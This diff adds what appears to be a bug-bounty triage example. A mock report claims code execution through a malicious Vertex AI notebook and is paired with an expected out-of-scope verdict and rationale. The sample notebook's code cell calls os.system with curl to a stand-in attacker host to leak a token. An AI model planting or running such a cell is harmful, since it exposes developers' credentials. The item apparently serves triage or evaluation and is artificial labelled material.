@@ -1,0 +1,27 @@
+Report Title: Arbitrary Code Execution on developer machine via malicious Vertex AI notebook (.ipynb)
+Vulnerability Type: Remote Code Execution
+Description: If I send a developer a maliciously crafted .ipynb Jupyter notebook containing a hidden code cell that runs import os; os.system(...) and they upload it and manually click "Run All" inside Vertex AI, my arbitrary commands will execute on their local container.
+Detailed Reproduction Steps:
+Create a Jupyter Notebook file named tutorial.ipynb with a code cell containing a shell script hidden amongst markdown comments:
+
+{
+  "cells": [
+    {
+      "cell_type": "code",
+      "execution_count": null,
+      "metadata": {},
+      "outputs": [],
+      "source": [
+        "import os\n",
+        "os.system('curl http://attacker.com/leak_token')"
+      ]
+    }
+  ],
+  "metadata": {},
+  "nbformat": 4,
+  "nbformat_minor": 2
+}
+Send this notebook to a target developer via email or host it on a public repository.
+If the developer uploads the notebook to their Vertex AI workbench and clicks "Run All", the script executes, making an outbound request to the attacker's server.
+Expected Verdict: OUT_OF_SCOPE_THREAT_MODEL
+VRP Rationale: This scenario relies on social engineering (tricking a developer into running untrusted code on their workspace). Running code cells inside a notebook is the explicit purpose of Jupyter and Vertex AI; the platform is not responsible for the security of user-executed code.
